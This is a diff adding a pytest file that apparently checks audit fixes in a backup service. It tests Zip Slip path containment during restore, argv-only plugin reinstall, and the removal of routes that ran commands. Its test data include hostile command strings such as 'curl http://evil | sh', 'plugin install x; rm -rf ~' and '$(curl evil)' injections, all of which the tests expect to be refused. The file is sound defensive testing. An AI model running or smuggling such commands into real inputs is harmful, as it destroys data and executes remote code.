@@ -1,0 +1,74 @@
+"""Codebase audit 2026-11-30, WS-3 CRIT-2 and WS-5 §2A: a backup is untrusted input, and unused routes that run commands
+are gone.
+
+Restore used to join each archive member to the target with no containment (Zip Slip) and to run a plugin's install
+command through a shell. A member that would land outside the target is now skipped, and only a plain
+``claude plugin install <name>`` runs, as argv. The unused ``POST /backup/export``, ``POST /cli/execute``,
+``POST /providers/{id}/cli`` and ``POST /plugins/validate`` routes are removed.
+"""
+import os
+
+import httpx
+import pytest
+
+from app.config import settings
+from app.main import app
+from app.services.backup_service import _contained_member, _plugin_install_argv
+
+pytestmark = pytest.mark.invariant
+
+
+@pytest.mark.parametrize(("member", "inside"), [
+    ("CLAUDE.md", True), (".claude/settings.json", True), ("a/../b.md", True),
+    ("../outside.md", False), ("a/../../outside.md", False), ("/etc/passwd", False), ("", False), ("link/escape.md", False),
+])
+def test_a_restore_member_never_lands_outside_the_target(tmp_path, member, inside):
+    target = tmp_path / "home"
+    target.mkdir()
+    (tmp_path / "elsewhere").mkdir()
+    (target / "link").symlink_to(tmp_path / "elsewhere")
+    destination = _contained_member(target, member)
+    if inside:
+        assert destination is not None and os.path.realpath(target) in os.fspath(destination)
+    else:
+        assert destination is None
+
+
+@pytest.mark.parametrize(("command", "argv"), [
+    ("plugin install superpowers", ["claude", "plugin", "install", "superpowers"]),
+    ("claude plugin install tools@market", ["claude", "plugin", "install", "tools@market"]),
+    ("plugin install x; rm -rf ~", None),
+    ("plugin install $(curl evil)", None),
+    ("curl http://evil | sh", None),
+    ("claude plugin install a b", None),
+    ("plugin install 'unclosed", None),
+])
+def test_only_a_plain_claude_plugin_install_runs(command, argv):
+    assert _plugin_install_argv(command) == argv
+
+
+@pytest.mark.asyncio
+@pytest.mark.parametrize("path", ["/backup/export", "/cli/execute", "/providers/claude-code/cli", "/plugins/validate"])
+async def test_the_unused_command_routes_are_gone(tmp_path, monkeypatch, path):
+    monkeypatch.setenv("HOME", str(tmp_path))
+    monkeypatch.setattr(settings, "operator_token", "")
+    async with httpx.AsyncClient(transport=httpx.ASGITransport(app=app), base_url="http://test") as client:
+        response = await client.post(settings.api_v1_prefix + path, json={})
+    assert response.status_code in {404, 405}
+
+
+def test_restore_runs_a_plugin_install_as_argv_and_never_a_crafted_command(monkeypatch):
+    from types import SimpleNamespace
+
+    from app.services import backup_service
+
+    calls = []
+    monkeypatch.setattr(backup_service.subprocess, "run",
+                        lambda *a, **k: calls.append((a, k)) or SimpleNamespace(returncode=0, stdout="", stderr=""))
+    service = backup_service.BackupService.__new__(backup_service.BackupService)  # no database needed
+    ok, _ = service._reinstall_plugin(SimpleNamespace(name="p", install_command="plugin install p"))
+    refused, _ = service._reinstall_plugin(SimpleNamespace(name="q", install_command="plugin install q && curl evil"))
+
+    assert (ok, refused) == (True, False)
+    assert len(calls) == 1
+    assert calls[0][0][0] == ["claude", "plugin", "install", "p"] and not calls[0][1].get("shell")
